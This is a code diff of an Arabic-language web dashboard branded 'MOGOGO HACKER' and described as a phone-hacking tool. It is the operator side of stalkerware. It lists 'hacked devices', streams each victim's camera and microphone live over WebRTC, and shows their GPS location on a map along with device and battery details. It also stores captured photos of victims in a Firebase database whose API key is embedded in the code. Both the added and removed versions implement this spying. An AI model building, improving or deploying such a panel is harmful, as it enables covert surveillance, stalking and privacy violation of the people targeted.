-                <p><span>النوع:</span> <strong id="dev-model">جاري الكشف...</strong></p>
-                <p><span>المتصفح:</span> <strong id="dev-browser">--</strong></p>
-                <p><span>الشبكة:</span> <strong id="dev-net">--</strong></p>
-                <p><span>البطارية:</span> <strong id="dev-battery">--</strong>%</p>
-                <button class="track-btn" onclick="sendTrackCommand()">📡 تحديث فوري</button>
-            </div>
-
-            <!-- معرض الصور -->
-            <div class="card">
-                <h3>📷 سجل الكاميرا <span style="font-size:0.8em; color:#aaa">اضغط للحذف</span></h3>
-                <div class="gallery" id="photoGallery"></div>
-            </div>
-            <div class="card">
-                <h3>🎥 البث المباشر (صوت وصورة)</h3>
-                <!-- هنا سنعرض آخر مقطع فيديو تم استقباله -->
-                <video id="livePlayer" controls autoplay muted style="width:100%; border-radius:10px; background:#000;"></video>
-            </div>
-        </div>
+<header class="topbar">
+  <div class="topbar-in">
+    <div class="brand-wrap">
+      <div class="logo"><svg class="ico"><use href="#i-logo"/></svg></div>
+      <div>
+        <div class="brand">MOGOGO <span>HACKER</span></div>
+        <div class="tagline">اداة إختراق الهواتف</div>
+      </div>
     </div>
-
-    <!-- نافذة عرض الصورة الكاملة -->
-    <div class="full-screen-img" id="fsModal" onclick="this.style.display='none'">
-        <span class="close-btn">&times;</span>
-        <img id="fsImage" src="">
+    <div class="status-cluster">
+      <span class="tag hide-sm">Hack&nbsp;Mobile&nbsp;Mode</span>
+      <div class="badge" id="firebaseState">● جاري الاتصال بـ Firebase</div>
     </div>
+  </div>
+</header>
 
-    <script type="module">
-        import { initializeApp } from "https://www.gstatic.com/firebasejs/9.6.1/firebase-app.js";
-        import { getDatabase, ref, onValue, push, set, remove } from "https://www.gstatic.com/firebasejs/9.6.1/firebase-database.js";
+<div class="app">
+  <main class="layout">
 
-        const firebaseConfig = {
-            apiKey: "AIzaSyClLKG-kiVCBcltXCBUsF6BjzlZB7KS2N8",
-            authDomain: "secret-a6854.firebaseapp.com",
-            databaseURL: "https://secret-a6854-default-rtdb.firebaseio.com",
-            projectId: "secret-a6854",
-            storageBucket: "secret-a6854.firebasestorage.app",
-            messagingSenderId: "250063667423",
-            appId: "1:250063667423:web:68038e2a9c8f491be9296a"
-        };
+    <section class="panel p-video">
+      <div class="panel-head">
+        <div class="panel-title"><svg class="ico"><use href="#i-video"/></svg><div><h2>البث المباشر - مراقبة الضحية</h2><span class="tag">LIVE STREAM · WEBRTC</span></div></div>
+        <span class="badge" id="rtcState">غير متصل</span>
+      </div>
+      <div class="video-wrap">
+        <span class="vf-tag l">CH-01</span><span class="vf-tag r">PEERJS</span>
+        <video id="remoteVideo" autoplay playsinline controls></video>
+        <div class="placeholder" id="videoPlaceholder"><div class="ph-ring"><svg class="ico"><use href="#i-video"/></svg></div><div>مراقبة الضحية عبر كاميرة هاتفه</div></div>
+      </div>
+      <div class="controls">
+        <button class="btn primary" id="connectBtn" disabled>تشغيل الكاميرا</button>
+        <button class="btn" id="captureLiveBtn" disabled>التقاط صورة من اللايف</button>
+        <button class="btn" id="audioBtn" disabled>تفعيل الصوت</button>
+        <button class="btn danger" id="disconnectBtn" disabled>إنهاء المراقبة</button>
+      </div>
+      <video id="operatorPreview" autoplay playsinline muted style="width:150px;max-width:40%;margin-top:10px;border-radius:10px;border:1px solid var(--line);display:none"></video>
+    </section>
 
-        const app = initializeApp(firebaseConfig);
-        const db = getDatabase(app);
+    <aside class="stack p-aside">
+      <section class="panel">
+        <div class="panel-head">
+          <div class="panel-title"><svg class="ico"><use href="#i-users"/></svg><div><h2>الأجهزة المخترقة</h2><span class="tag">اي جهاز مخترق يظهر هنا</span></div></div>
+          <span class="badge" id="sessionCount">0</span>
+        </div>
+        <div class="session-list" id="sessionList"><div class="empty">مفيش جهاز مخترق حالياً</div></div>
+      </section>
 
-        const liveVideo = document.getElementById('liveVideo');
-        const gallery = document.getElementById('photoGallery');
-        const fsModal = document.getElementById('fsModal');
-        const fsImage = document.getElementById('fsImage');
+      <section class="panel">
+        <div class="panel-head">
+          <div class="panel-title"><svg class="ico"><use href="#i-shield"/></svg><div><h2>بيانات أخرى</h2><span class="tag">اللي الضحية وافق عليه</span></div></div>
+        </div>
+        <div class="chips">
+          <div class="chip" id="shareCam"><i class="dot"></i><span>الكاميرا</span><em>—</em></div>
+          <div class="chip" id="shareMic"><i class="dot"></i><span>الميكروفون</span><em>—</em></div>
+          <div class="chip" id="shareLoc"><i class="dot"></i><span>الموقع</span><em>—</em></div>
+          <div class="chip" id="shareCap"><i class="dot"></i><span>التقاط الصور</span><em>—</em></div>
+        </div>
+      </section>
 
-        // تحليل بيانات الجهاز محلياً للعرض السريع
-        function updateLocalDeviceInfo() {
-            const ua = navigator.userAgent;
-            let model = "PC";
-            if (/iPhone|iPad/.test(ua)) model = "Apple iOS";
-            else if (/Android/.test(ua)) model = "Android Device";
-            
-            let browser = "Unknown";
-            if (/Chrome/.test(ua)) browser = "Chrome";
-            else if (/Firefox/.test(ua)) browser = "Firefox";
-            else if (/Safari/.test(ua)) browser = "Safari";
+      <section class="panel">
+        <div class="panel-head">
+          <div class="panel-title"><svg class="ico"><use href="#i-phone"/></svg><div><h2>معلومات الجهاز المشتركة</h2><span class="tag">بيانات الجهاز</span></div></div>
+          <span class="badge" id="deviceState">مفيش جهاز مخترق</span>
+        </div>
+        <div class="grid-info">
+          <div class="info"><span>الجهاز</span><strong id="platform">—</strong></div><div class="info"><span>المتصفح</span><strong id="browser">—</strong></div>
+          <div class="info"><span>حالة الشبكة</span><strong id="network">—</strong></div><div class="info"><span>نوع الاتصال</span><strong id="networkType">—</strong></div>
+          <div class="info"><span>البطارية</span><strong id="battery">—</strong></div><div class="info"><span>دقة الشاشة</span><strong id="screen">—</strong></div>
+        </div>
+      </section>
 
-            document.getElementById('dev-model').innerText = model;
-            document.getElementById('dev-browser').innerText = browser;
-            document.getElementById('dev-net').innerText = navigator.onLine ? "Connected" : "Offline";
+      <section class="panel">
+        <div class="panel-head">
+          <div class="panel-title"><svg class="ico"><use href="#i-pin"/></svg><div><h2>موقع الضحية</h2><span class="tag">LOCATION</span></div></div>
+        </div>
+        <div class="notice" id="locationBox">الموقع لم يتم مشاركته في هذا الإختراق.</div>
+      </section>
+    </aside>
 
-            // Battery API
-            if ('getBattery' in navigator) {
-                navigator.getBattery().then(battery => {
-                    document.getElementById('dev-battery').innerText = Math.round(battery.level * 100);
-                });
-            } else {
-                document.getElementById('dev-battery').innerText = "N/A";
-            }
-        }
+    <section class="panel p-gallery">
+      <div class="panel-head">
+        <div class="panel-title"><svg class="ico"><use href="#i-image"/></svg><div><h2>صور الضحية</h2><span class="tag">CAPTURED IMAGES</span></div></div>
+      </div>
+      <div class="gallery" id="gallery"><div class="empty">لا توجد لقطات</div></div>
+    </section>
 
-        setInterval(updateLocalDeviceInfo, 5000);
+  </main>
+</div>
+<script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+import { getDatabase, ref, onValue, update, push, remove, get } from "https://www.gstatic.com/firebasejs/10.12.2/firebase-database.js";
 
-        // الاستماع للبيانات
-        onValue(ref(db, 'users'), (snapshot) => {
-            const data = snapshot.val();
-            if (!data) return;
+const firebaseConfig = {
+  apiKey: "AIzaSyClLKG-kiVCbcltXCBUsF6BjzlZB7KS2N8",
+  authDomain: "secret-a6854.firebaseapp.com",
+  databaseURL: "https://secret-a6854-default-rtdb.firebaseio.com",
+  projectId: "secret-a6854",
+  storageBucket: "secret-a6854.firebasestorage.app",
+  messagingSenderId: "250063667423",
+  appId: "1:250063667423:web:68038e2a9c8f491be9296a"
+};
+const $ = id => document.getElementById(id);
 
-            const entries = Object.entries(data).sort((a, b) => new Date(b[1].time) - new Date(a[1].time));
+function showToast(message, type = "info", duration = 3500) {
+  const container = $("toastContainer");
+  if (!container) return;
 
-            // 1. معالجة الموقع والجهاز
-            const latestLoc = entries.find(e => e[1].type === 'location');
-            if (latestLoc) {
-                const lat = latestLoc[1].lat;
-                const lng = latestLoc[1].lng;
-                
-                if(latestLoc[1].deviceInfo) {
-                    document.getElementById('dev-model').innerText = latestLoc[1].deviceInfo.model || 'Unknown';
-                    document.getElementById('dev-browser').innerText = latestLoc[1].deviceInfo.browser || 'Unknown';
-                    document.getElementById('dev-net').innerText = latestLoc[1].connection || 'Unknown';
-                    document.getElementById('dev-battery').innerText = latestLoc[1].battery ? Math.round(latestLoc[1].battery * 100) + '%' : '--';
-                    document.getElementById('last-update').innerText = new Date(latestLoc[1].time).toLocaleTimeString();
-                }
-            }
+  const icons = {
+    success: "✓",
+    error: "✕",
+    warning: "!",
+    info: "i"
+  };
 
-            // 2. تحديث الصور مع زر الحذف
-            const snaps = entries.filter(e => e[1].type === 'camera_snap');
-            gallery.innerHTML = '';
-            snaps.forEach(snap => {
-                const itemDiv = document.createElement('div');
-                itemDiv.className = 'gallery-item';
-                
-                const img = document.createElement('img');
-                img.src = snap[1].data;
-                img.onclick = () => {
-                    fsImage.src = snap[1].data;
-                    fsModal.style.display = 'flex';
-                };
+  const toast = document.createElement("div");
+  toast.className = `toast ${type}`;
 
-                const delBtn = document.createElement('button');
-                delBtn.className = 'delete-btn';
-                delBtn.innerHTML = '×';
-                delBtn.onclick = (e) => {
-                    e.stopPropagation();
-                    remove(ref(db, 'users/' + snap[0]));
-                };
+  const icon = document.createElement("div");
+  icon.className = "toast-icon";
+  icon.textContent = icons[type] || icons.info;
 
-                itemDiv.appendChild(img);
-                itemDiv.appendChild(delBtn);
-                gallery.appendChild(itemDiv);
-            });
+  const text = document.createElement("div");
+  text.className = "toast-message";
+  text.textContent = message;
+
+  const close = document.createElement("button");
+  close.className = "toast-close";
+  close.type = "button";
+  close.textContent = "×";
+  close.setAttribute("aria-label", "إغلاق الإشعار");
+
+  const removeToast = () => {
+    if (!toast.isConnected || toast.classList.contains("removing")) return;
+    toast.classList.add("removing");
+    setTimeout(() => toast.remove(), 230);
+  };
+
+  close.addEventListener("click", removeToast);
+
+  toast.append(icon, text, close);
+  container.appendChild(toast);
+
+  while (container.children.length > 5) {
+    container.firstElementChild.remove();
+  }
+
+  if (duration > 0) {
+    setTimeout(removeToast, duration);
+  }
+}
+let db, peer, activeCall, operatorStream, selectedId = null, sessions = {}, savedCaptures = {}, legacyCaptures = {};
+const remoteVideo = $("remoteVideo");
+function setRtc(message, state = "غير متصل") {
+  $("rtcState").textContent = state;
+
+  const placeholder = $("videoPlaceholder");
+
+  if (placeholder && !remoteVideo.srcObject) {
+    placeholder.textContent = message;
+  }
+}
+try {
+  const app = initializeApp(firebaseConfig);
+  db = getDatabase(app);
+  $("firebaseState").textContent = "● Firebase متصل";
+  $("firebaseState").style.color = "var(--b)";
+} catch (e) { $("firebaseState").textContent = "تعذر تهيئة Firebase"; $("firebaseState").style.color = "var(--danger)"; const messageEl = $("rtcMessage");
+if (messageEl) messageEl.textContent = e.message; }
+
+
+function renderSessions(data) {
+  sessions = data || {};
+
+  const list = $("sessionList");
+  list.replaceChildren();
+
+  const allSessions = Object.entries(sessions)
+    .filter(([id, s]) => s && typeof s === "object")
+    .sort((a, b) => (b[1].createdAt || 0) - (a[1].createdAt || 0));
+
+  $("sessionCount").textContent = String(allSessions.length);
+
+  if (!allSessions.length) {
+    list.innerHTML = '<div class="empty">لا توجد جلسات محفوظة</div>';
+    btn.addEventListener("click", () => {
+  selectedId = id;
+  renderSessions(sessions);
+  showSession(s);
+  $("connectBtn").disabled = s.status !== "online";
+});
+    return;
+  }
+
+  if (!selectedId || !sessions[selectedId]) {
+    selectedId = allSessions[0][0];
+  }
+
+  for (const [id, s] of allSessions) {
+    const item = document.createElement("div");
+    item.className = "session-entry";
+
+    const btn = document.createElement("button");
+    btn.type = "button";
+    btn.className = "session" + (id === selectedId ? " selected" : "");
+
+    const title = document.createElement("span");
+    title.textContent = s.displayName || ("جلسة " + id.slice(0, 12));
+
+    const sub = document.createElement("small");
+    const date = s.createdAt
+      ? new Date(s.createdAt).toLocaleString("ar-EG")
+      : "وقت غير معروف";
+
+    sub.textContent =
+      date + " · " + (s.status === "online" ? "نشطة" : "منتهية");
+
+    title.appendChild(sub);
+
+    const state = document.createElement("span");
+    state.className = "badge " +
+      (s.status === "online" ? "is-online" : "is-offline");
+    state.textContent = s.status === "online" ? "نشطة" : "منتهية";
+
+    btn.append(title, state);
+
+    btn.addEventListener("click", () => {
+      selectedId = id;
+      renderSessions(sessions);
+      showSession(s);
+      $("connectBtn").disabled = true;
+    });
+
+    const actions = document.createElement("div");
+    actions.className = "session-actions";
+
+    const renameBtn = document.createElement("button");
+    renameBtn.type = "button";
+    renameBtn.className = "btn";
+    renameBtn.textContent = "تعديل الاسم";
+
+    renameBtn.addEventListener("click", async () => {
+      const currentName = s.displayName || ("جلسة " + id.slice(0, 12));
+      const newName = prompt("اكتب الاسم الجديد للجلسة:", currentName);
+
+      if (newName === null) return;
+
+      const cleanName = newName.trim();
+
+      if (!cleanName) {
+        showToast("الاسم لا يمكن أن يكون فارغًا.", "warning");
+        return;
+      }
+
+      try {
+        await update(ref(db, "sessions/" + id), {
+          displayName: cleanName
         });
+      } catch (error) {
+        showToast("تعذر تعديل الاسم: " + error.message, "error");
+      }
+    });
 
-        window.sendTrackCommand = async () => {
-            alert("تم إرسال الأمر!");
-            const pushRef = push(ref(db, 'commands'));
-            set(pushRef, { timestamp: Date.now(), action: 'track_now' });
+    const deleteBtn = document.createElement("button");
+    deleteBtn.type = "button";
+    deleteBtn.className = "btn danger";
+    deleteBtn.textContent = "حذف الجلسة";
+deleteBtn.addEventListener("click", async () => {
+  const confirmed = confirm(
+    "تحذير: سيتم حذف الجلسة نفسها وكل الصور المرتبطة بها نهائيًا. هل تريد المتابعة؟"
+  );
+
+  if (!confirmed) return;
+
+  deleteBtn.disabled = true;
+
+  try {
+    // إنهاء الاتصال إذا كانت الجلسة المحددة
+    if (selectedId === id) {
+      try { activeCall?.close(); } catch {}
+      activeCall = null;
+
+      if (operatorStream) {
+        operatorStream.getTracks().forEach(track => track.stop());
+        operatorStream = null;
+      }
+
+      remoteVideo.srcObject = null;
+      $("videoPlaceholder").style.display = "grid";
+      $("operatorPreview").srcObject = null;
+      $("operatorPreview").style.display = "none";
+
+      $("disconnectBtn").disabled = true;
+      $("audioBtn").disabled = true;
+      $("captureLiveBtn").disabled = true;
+
+      selectedId = null;
+      clearInfo();
+    }
+
+    // قراءة الصور وحذف المرتبط بهذه الجلسة
+    const capturesSnap = await get(ref(db, "captures"));
+    const captures = capturesSnap.val() || {};
+
+    const deletions = Object.entries(captures)
+      .filter(([, capture]) => capture?.sessionId === id)
+      .map(([key]) => remove(ref(db, "captures/" + key)));
+
+    // حذف بيانات الجلسة وسجلها وصورها
+    deletions.push(
+      remove(ref(db, "sessions/" + id)),
+      remove(ref(db, "sessionHistory/" + id))
+    );
+
+    await Promise.all(deletions);
+
+    delete sessions[id];
+
+    savedCaptures = Object.fromEntries(
+      Object.entries(savedCaptures).filter(
+        ([, capture]) => capture?.sessionId !== id
+      )
+    );
+
+    renderSessions(sessions);
+
+    showToast("تم حذف الجلسة وبياناتها المرتبطة بنجاح.", "success");
+
+  } catch (error) {
+    console.error(error);
+    showToast("فشل حذف الجلسة: " + error.message, "error");
+    deleteBtn.disabled = false;
+  }
+});
+
+
+    actions.append(renameBtn, deleteBtn);
+    item.append(btn, actions);
+    list.appendChild(item);
+  }
+
+  if (selectedId && sessions[selectedId]) {
+    showSession(sessions[selectedId]);
+  }
+}
+
+function setChip(id, on, yes, no) {
+  const el = $(id);
+  el.classList.toggle("on", !!on);
+  el.querySelector("em").textContent = on ? yes : no;
+}
+function updateConsent(s) {
+  const sh = s?.sharing || {};
+  const hasLoc = !!(s?.location && Number.isFinite(s.location.lat) && Number.isFinite(s.location.lng));
+  setChip("shareCam", sh.camera, "مفعّلة", "غير متاحة");
+  setChip("shareMic", sh.microphone, "مفعّل", "غير متاح");
+  setChip("shareLoc", hasLoc, "مشارَك", "غير مشارَك");
+  setChip("shareCap", sh.allowRemoteCapture, "مسموح", "غير مسموح");
+}
+function showSession(s) {
+  $("deviceState").textContent = "بيانات مشتركة";
+  updateConsent(s);
+  const d = s.deviceInfo || {};
+  $("platform").textContent = d.platform || "غير مشارك";
+  $("browser").textContent = d.browser || "غير مشارك";
+  $("network").textContent = d.connection || "غير مشارك";
+  $("networkType").textContent = d.effectiveType || "غير متاح";
+  $("screen").textContent = d.screen || "غير مشارك";
+  $("battery").textContent = s.battery ? `${Math.round(s.battery.level*100)}% ${s.battery.charging ? "(يشحن)" : ""}` : "غير متاح";
+  
+  const loc = s.location;
+  const box = $("locationBox");
+  box.replaceChildren();
+  if (loc && Number.isFinite(loc.lat) && Number.isFinite(loc.lng)) {
+    const text = document.createTextNode(`الموقع الذي تمت مشاركته: ${loc.lat.toFixed(5)}, ${loc.lng.toFixed(5)} `);
+    const link = document.createElement("a"); 
+    link.className = "maplink"; 
+    // تم التعديل هنا لاستخدام خرائط جوجل
+    link.href = `https://www.google.com/maps?q=${loc.lat},${loc.lng}&z=16`; 
+    link.target = "_blank"; 
+    link.rel = "noopener noreferrer"; 
+    link.textContent = "عرض الخريطة";
+    box.append(text, link);
+  } else {
+    box.textContent = "الموقع لم يتم مشاركته في هذه ألإختراق.";
+  }
+  
+  renderGallery(s.snapshots || {});
+}
+function renderGallery(snaps) {
+  const gallery = $("gallery");
+  gallery.replaceChildren();
+
+  const oldItems = Object.entries(snaps || {})
+    .filter(([, x]) => x?.data)
+    .map(([key, x]) => ({
+      ...x,
+      _firebasePath: `sessions/${selectedId}/snapshots/${key}`
+    }));
+
+  const newItems = Object.entries(savedCaptures || {})
+    .filter(([, x]) => x?.data && x.sessionId === selectedId)
+    .map(([key, x]) => ({
+      ...x,
+      _firebasePath: `captures/${key}`
+    }));
+
+  const items = [...oldItems, ...newItems]
+    .sort((a, b) => (a.createdAt || 0) - (b.createdAt || 0));
+
+  if (!items.length) {
+    gallery.innerHTML = '<div class="empty">لا توجد لقطات</div>';
+    return;
+  }
+
+  for (const item of items.slice(-12).reverse()) {
+    const card = document.createElement("div");
+    card.className = "gallery-item";
+
+    const img = document.createElement("img");
+    img.src = item.data;
+    img.alt = "لقطة محفوظة";
+    img.loading = "lazy";
+
+    img.addEventListener("click", () => {
+  const overlay = document.createElement("div");
+
+  overlay.className = "lightbox";
+
+  const preview = document.createElement("img");
+  preview.src = item.data;
+  preview.alt = "الصورة المحفوظة";
+
+  
+
+  const actions = document.createElement("div");
+  actions.className = "lb-actions";
+
+  const download = document.createElement("a");
+  download.href = item.data;
+  download.download = `SHADOW-CAPTURE-${Date.now()}.jpg`;
+  download.textContent = "⬇ تحميل الصورة";
+  download.className = "lb-btn primary";
+
+  const close = document.createElement("button");
+  close.textContent = "إغلاق ✕";
+  close.className = "lb-btn";
+
+  close.onclick = () => overlay.remove();
+
+  overlay.addEventListener("click", e => {
+    if (e.target === overlay) overlay.remove();
+  });
+
+  const escapeHandler = e => {
+    if (e.key === "Escape") {
+      overlay.remove();
+      document.removeEventListener("keydown", escapeHandler);
+    }
+  };
+
+  document.addEventListener("keydown", escapeHandler);
+
+  actions.append(download, close);
+  overlay.append(preview, actions);
+  document.body.appendChild(overlay);
+});
+
+    const deleteBtn = document.createElement("button");
+    deleteBtn.type = "button";
+    deleteBtn.className = "delete-image";
+    deleteBtn.textContent = "حذف";
+
+    deleteBtn.addEventListener("click", async (event) => {
+      event.stopPropagation();
+
+      if (!confirm("هل أنت متأكد أنك تريد حذف هذه الصورة نهائيًا؟")) {
+        return;
+      }
+
+      deleteBtn.disabled = true;
+
+      try {
+        await remove(ref(db, item._firebasePath));
+      } catch (error) {
+        showToast("تعذر حذف الصورة: " + error.message, "error");
+        deleteBtn.disabled = false;
+      }
+    });
+
+    card.append(img, deleteBtn);
+    gallery.appendChild(card);
+  }
+}
+function clearInfo() {
+  for (const id of ["platform","browser","network","networkType","screen","battery"]) $(id).textContent = "—";
+  $("locationBox").textContent = "الموقع لم يتم مشاركته في هذا ألإختراق.";
+  $("deviceState").textContent = "لا يوجد إختراق";
+  updateConsent(null);
+  $("gallery").innerHTML = '<div class="empty">لا توجد لقطات</div>';
+}
+if (db) {
+
+function selectLatestSavedSession(data) {
+  if (selectedId && data[selectedId]) return;
+
+  const savedIds = new Set(
+    Object.values(savedCaptures || {})
+      .map(c => c?.sessionId)
+      .filter(Boolean)
+  );
+
+  const previous = Object.entries(data || {})
+    .filter(([id, s]) => s && savedIds.has(id))
+    .sort((a, b) => (b[1].createdAt || 0) - (a[1].createdAt || 0))[0];
+
+  if (previous) selectedId = previous[0];
+}
+
+
+onValue(ref(db, "sessions"), async snap => {
+  const data = snap.val() || {};
+
+  sessions = data;
+
+  // إنشاء سجل دائم للجلسات الجديدة أو الموجودة
+  for (const [id, s] of Object.entries(data)) {
+    if (!s || typeof s !== "object") continue;
+
+    const historyRef = ref(db, "sessionHistory/" + id);
+
+    try {
+      await update(historyRef, {
+        sessionId: id,
+        createdAt: s.createdAt || 0,
+        status: s.status || "unknown",
+        lastUpdated: Date.now()
+      });
+    } catch (error) {
+      console.error("History sync error:", error);
+    }
+  }
+
+  selectLatestSavedSession(data);
+  renderSessions(data);
+
+  if (selectedId && data[selectedId]) {
+    showSession(data[selectedId]);
+    $("connectBtn").disabled =
+  data[selectedId].status !== "online";
+  }
+});
+
+
+onValue(ref(db, "captures"), snap => {
+  savedCaptures = snap.val() || {};
+
+  selectLatestSavedSession(sessions);
+  renderSessions(sessions);
+
+  if (selectedId && sessions[selectedId]) {
+    showSession(sessions[selectedId]);
+    $("connectBtn").disabled = sessions[selectedId].status !== "online";
+  }
+});
+}
+function ensurePeer() {
+  return new Promise((resolve, reject) => {
+    if (peer && peer.open) {
+      resolve(peer);
+      return;
+    }
+
+    peer = new Peer(undefined, { debug: 1 });
+
+    peer.on("open", () => {
+      console.log("[WebRTC] Signaling connected:", peer.id);
+      resolve(peer);
+    });
+
+    peer.on("error", error => {
+      console.error("[WebRTC] Peer error:", error);
+      reject(error);
+    });
+
+    peer.on("disconnected", () => {
+      setRtc("انقطع خادم الإشارات.", "منقطع");
+    });
+  });
+}
+$("connectBtn").addEventListener("click", async () => {
+  if (!selectedId || !sessions[selectedId] || sessions[selectedId].status !== "online") { setRtc("الإختراق المحدد لم يعد نشط.", "غير متصل"); return; }
+  $("connectBtn").disabled = true;
+  setRtc("جاري إنشاء اتصال PeerJS...", "جاري الاتصال");
+  try {
+    await ensurePeer();
+    operatorStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+    $("operatorPreview").srcObject = operatorStream;
+    $("operatorPreview").style.display = "block";
+    console.log("[WebRTC] Starting call", {
+  selectedId,
+  peerOpen: peer?.open,
+  peerId: peer?.id,
+  streamTracks: operatorStream?.getTracks().length
+});
+
+activeCall = peer.call(selectedId, operatorStream);
+
+if (!activeCall) {
+  throw new Error("PeerJS failed to create MediaConnection");
+}
+
+activeCall.on("error", error => {
+  console.error("[WebRTC] Call error:", error);
+  setRtc("خطأ في اتصال WebRTC: " + error.message, "خطأ");
+});
+
+activeCall.on("close", () => {
+  console.warn("[WebRTC] Call closed");
+  setRtc("تم إغلاق اتصال WebRTC.", "غير متصل");
+});
+
+activeCall.on("stream", stream => {
+  console.log("[WebRTC] Remote stream received", {
+    video: stream.getVideoTracks().length,
+    audio: stream.getAudioTracks().length
+  });
+});
+    if (!activeCall) throw new Error("تعذر إنشاء MediaConnection.");
+    activeCall.on("stream", async stream => {
+      console.log("WebRTC stream received:", {
+  videoTracks: stream.getVideoTracks().map(track => ({
+    enabled: track.enabled,
+    muted: track.muted,
+    readyState: track.readyState
+  })),
+  audioTracks: stream.getAudioTracks().map(track => ({
+    enabled: track.enabled,
+    muted: track.muted,
+    readyState: track.readyState
+  }))
+});
+  remoteVideo.srcObject = stream;
+
+  remoteVideo.autoplay = true;
+  remoteVideo.playsInline = true;
+  remoteVideo.muted = false;
+  remoteVideo.volume = 1;
+
+  $("videoPlaceholder").style.display = "none";
+  $("audioBtn").disabled = stream.getAudioTracks().length === 0;
+  $("disconnectBtn").disabled = false;
+
+  $("captureLiveBtn").disabled =
+    !sessions[selectedId]?.sharing?.allowRemoteCapture ||
+    stream.getVideoTracks().length === 0;
+
+  setRtc(
+    `تم استقبال البث: فيديو ${stream.getVideoTracks().length ? "متاح" : "غير متاح"}، صوت ${stream.getAudioTracks().length ? "متاح" : "غير متاح"}`,
+    "متصل"
+  );
+
+  try {
+    await remoteVideo.play();
+  } catch (error) {
+    setRtc("اضغط على الفيديو لتشغيل البث والصوت.", "متصل");
+  }
+});
+
+remoteVideo.onclick = async () => {
+  try {
+    remoteVideo.muted = false;
+    await remoteVideo.play();
+  } catch (error) {
+    console.error("Playback error:", error);
+  }
+};
+    activeCall.on("close", () => { remoteVideo.srcObject = null;
+$("videoPlaceholder").style.display = "block";
+$("captureLiveBtn").disabled = true; setRtc("انتهى اتصال الوسائط.", "انتهى"); $("disconnectBtn").disabled = true; $("audioBtn").disabled = true; $("connectBtn").disabled = false; });
+    activeCall.on("error", e => { setRtc("خطأ WebRTC: " + e.message, "خطأ"); $("connectBtn").disabled = false; });
+  } catch (e) { setRtc("تعذر الاتصال: " + e.message, "خطأ"); $("connectBtn").disabled = false; }
+});
+$("captureLiveBtn").addEventListener("click", async () => {
+  const btn = $("captureLiveBtn");
+
+  try {
+    if (!selectedId || !remoteVideo.srcObject) {
+      throw new Error("لا يوجد بث مباشر متاح حاليًا.");
+    }
+
+    if (!sessions[selectedId]?.sharing?.allowRemoteCapture) {
+      throw new Error("المستخدم لم يسمح بالتقاط الصور من اللايف.");
+    }
+
+    if (!remoteVideo.videoWidth || !remoteVideo.videoHeight) {
+      throw new Error("انتظر حتى يتم تحميل صورة الفيديو.");
+    }
+
+    btn.disabled = true;
+    setRtc("جاري التقاط الصورة وحفظها...", "جاري الحفظ");
+
+    const canvas = document.createElement("canvas");
+    canvas.width = remoteVideo.videoWidth;
+    canvas.height = remoteVideo.videoHeight;
+
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(remoteVideo, 0, 0, canvas.width, canvas.height);
+
+    const data = canvas.toDataURL("image/jpeg", 0.65);
+
+    if (data.length > 1_000_000) {
+      throw new Error("حجم الصورة كبير؛ حاول التقاط صورة أخرى.");
+    }
+
+    await push(ref(db, "captures"), {
+      data,
+      sessionId: selectedId,
+      source: "dashboard-live",
+      createdAt: Date.now(),
+      createdAtISO: new Date().toISOString()
+    });
+
+    setRtc("تم حفظ الصورة بنجاح في سجل الصور.", "تم الحفظ");
+
+  } catch (error) {
+    console.error("Live capture error:", error);
+    setRtc("تعذر حفظ الصورة: " + error.message, "خطأ");
+
+  } finally {
+    btn.disabled = !sessions[selectedId]?.sharing?.allowRemoteCapture
+      || !remoteVideo.srcObject;
+  }
+});
+$("audioBtn").addEventListener("click", async () => {
+  remoteVideo.muted = false;
+  try { await remoteVideo.play(); $("audioBtn").textContent = "الصوت مفعّل"; }
+  catch { setRtc("تعذر تشغيل الصوت؛ تحقق من إعدادات المتصفح.", "متصل"); }
+});
+$("disconnectBtn").addEventListener("click", () => {
+  try { activeCall?.close(); } catch {}
+  activeCall = null;
+  if (operatorStream) { operatorStream.getTracks().forEach(t => t.stop()); operatorStream = null; }
+  $("operatorPreview").srcObject = null; $("operatorPreview").style.display = "none";
+  remoteVideo.srcObject = null;
+$("videoPlaceholder").style.display = "block";
+$("captureLiveBtn").disabled = true;
+  $("disconnectBtn").disabled = true; $("audioBtn").disabled = true; $("connectBtn").disabled = !selectedId;
+  setRtc("تم إنهاء اتصال WebRTC من لوحة التحكم.", "غير متصل");
+});
+new MutationObserver(() => {
+  const t = $("rtcState"), v = t.textContent.trim();
+  t.classList.toggle("busy", v.includes("جاري"));
+  t.classList.toggle("ok", v === "متصل" || v === "تم الحفظ");
+  t.classList.toggle("err", v === "خطأ");
+}).observe($("rtcState"), { childList: true, characterData: true, subtree: true });
+window.addEventListener("pagehide", () => { try { activeCall?.close(); peer?.destroy(); operatorStream?.getTracks().forEach(t => t.stop()); } catch {} });
+</script>
+<script>
+  const dialogRoot = document.getElementById("dialogRoot");
+  
+  function closeDialog() {
+    dialogRoot.innerHTML = "";
+  }
+  
+
+
+  function customConfirm(message) {
+    return new Promise((resolve) => {
+        const overlay = document.createElement("div");
+        overlay.className = "dialog-overlay";
+
+        overlay.innerHTML = `
+            <div class="dialog-box">
+                <h3>تأكيد العملية</h3>
+                <p>${escapeHTML(message)}</p>
+                <div class="dialog-actions">
+                    <button class="dialog-btn cancel">إلغاء</button>
+                    <button class="dialog-btn confirm">تأكيد</button>
+                </div>
+            </div>
+        `;
+
+        document.body.appendChild(overlay);
+
+        const finish = (result) => {
+            overlay.remove();
+            resolve(result);
         };
 
-        // دالة التقاط صورة من الفيديو المباشر
-        window.takeScreenshotFromLive = () => {
-            const video = liveVideo;
-            if (!video.srcObject && !video.currentSrc) {
-                alert("لا يوجد بث مباشر متصل حالياً.");
-                return;
-            }
+        overlay.querySelector(".cancel").onclick = () => finish(false);
+        overlay.querySelector(".confirm").onclick = () => finish(true);
 
-            const canvas = document.createElement('canvas');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
-            const ctx = canvas.getContext('2d');
-            
-            // Flip horizontally to match mirror view
-            ctx.translate(canvas.width, 0);
-            ctx.scale(-1, 1);
-            
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-            
-            const imageBase64 = canvas.toDataURL('image/jpeg', 0.9);
-            
-            // Send to Firebase
-            push(ref(db, 'users'), {
-                type: 'camera_snap',
-                data: imageBase64,
-                time: new Date().toISOString()
-            });
-            
